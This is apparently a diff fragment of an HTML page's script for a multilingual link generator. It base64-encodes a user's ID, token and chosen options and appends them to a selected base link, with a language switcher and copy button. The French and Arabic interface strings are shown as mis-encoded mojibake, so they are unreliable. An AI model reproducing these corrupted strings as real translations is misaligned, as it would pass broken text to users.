+        select_link: "SÃ©lectionnez le lien de base:",
+        btn_generate: "GÃ©nÃ©rer le lien",
+        btn_copy: "Copier le lien",
+        copied: "CopiÃ© !",
+        alert_missing: "Veuillez d'abord entrer l'ID et le jeton !"
+    }
+};
+
+let currentLang = 'en';
+
+function toggleLangMenu() {
+    const menu = document.getElementById('langMenu');
+    menu.classList.toggle('show');
+}
+
+function setLang(lang) {
+    currentLang = lang;
+
+    document.getElementById('langLabel').textContent = {
+        ar: 'Ø§ÙØ¹Ø±Ø¨ÙØ©',
+        en: 'English',
+        de: 'Deutsch',
+        fr: 'FranÃ§ais'
+    }[lang];
+
+    document.getElementById('langMenu').classList.remove('show');
+
+    document.documentElement.lang = lang;
+    document.documentElement.dir = (lang === 'ar') ? 'rtl' : 'ltr';
+
+    document.querySelectorAll('[data-i18n]').forEach(el => {
+        const key = el.getAttribute('data-i18n');
+        if (translations[lang][key]) {
+            el.textContent = translations[lang][key];
+        }
+    });
+
+    document.querySelectorAll('[data-i18n-placeholder]').forEach(el => {
+        const key = el.getAttribute('data-i18n-placeholder');
+        if (translations[lang][key]) {
+            el.placeholder = translations[lang][key];
+        }
+    });
+
+    updateTypedLine(lang);
+}
+
+const typedMessages = {
+    en: '> initializing secure module... ready_',
+    ar: '> Ø¬Ø§Ø±Ù ØªÙÙØ¦Ø© ÙØ­Ø¯Ø© Ø§ÙØªØ´ÙÙØ±... Ø¬Ø§ÙØ²_',
+    de: '> sicheres Modul wird initialisiert... bereit_',
+    fr: '> initialisation du module sÃ©curisÃ©... prÃªt_'
+};
+
+let typedInterval = null;
+
+function updateTypedLine(lang) {
+    const target = document.getElementById('typedText');
+    if (!target) return;
+    if (typedInterval) clearInterval(typedInterval);
+    const fullText = typedMessages[lang] || typedMessages.en;
+    let i = 0;
+    target.textContent = '';
+    typedInterval = setInterval(() => {
+        if (i < fullText.length) {
+            target.textContent += fullText.charAt(i);
+            i++;
+        } else {
+            clearInterval(typedInterval);
+            typedInterval = null;
+        }
+    }, 45);
+}
+
+document.addEventListener('click', function(event) {
+    const switcher = document.querySelector('.lang-switcher');
+    if (!switcher.contains(event.target)) {
+        document.getElementById('langMenu').classList.remove('show');
+    }
+});
+
+function generate() {
+    const id = document.getElementById("id").value.trim();
+    const token = document.getElementById("token").value.trim();
+
+    if (!id || !token) {
+        alert(translations[currentLang].alert_missing);
+        return;
+    }
+
+    const params = new URLSearchParams();
+    params.set("id", id);
+    params.set("token", token);
+
+    document.querySelectorAll('input[type="checkbox"]:checked')
+    .forEach(item => params.append(item.value, ""));
+
+    const encoded = btoa(unescape(encodeURIComponent(params.toString())));
+
+    const selectedBase = document.querySelector('input[name="base-link"]:checked').value;
+    const finalUrl = selectedBase + encoded;
+
+    const resultBox = document.getElementById("resultBox");
+    const resultInput = document.getElementById("result");
+
+    resultInput.value = finalUrl;
+    resultBox.style.display = "block";
+
+    const copyBtn = document.getElementById("copyBtn");
+    copyBtn.classList.remove("copied");
+    copyBtn.innerHTML = '<svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M16 1H4c-1.1 0-2 .9-2 2v14h2V3h12V1zm3 4H8c-1.1 0-2 .9-2 2v14c0 1.1.9 2 2 2h11c1.1 0 2-.9 2-2V7c0-1.1-.9-2-2-2zm0 16H8V7h11v14z"/></svg> ' + translations[currentLang].btn_copy;
+}
+
+function copyLink() {
+    const result = document.getElementById("result");
+    if (!result.value) return;
+
+    navigator.clipboard.writeText(result.value).then(() => {
+        const copyBtn = document.getElementById("copyBtn");
+        copyBtn.classList.add("copied");
+
+        copyBtn.innerHTML = '<svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg> ' + translations[currentLang].copied;
+
+        setTimeout(() => {
+            copyBtn.classList.remove("copied");
+            copyBtn.innerHTML = '<svg width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M16 1H4c-1.1 0-2 .9-2 2v14h2V3h12V1zm3 4H8c-1.1 0-2 .9-2 2v14c0 1.1.9 2 2 2h11c1.1 0 2-.9 2-2V7c0-1.1-.9-2-2-2zm0 16H8V7h11v14z"/></svg> ' + translations[currentLang].btn_copy;
+        }, 2000);
+    });
+}
+
+window.addEventListener('DOMContentLoaded', () => {
+    updateTypedLine('en');
+});
+</script>
+
+</body>
+</html>
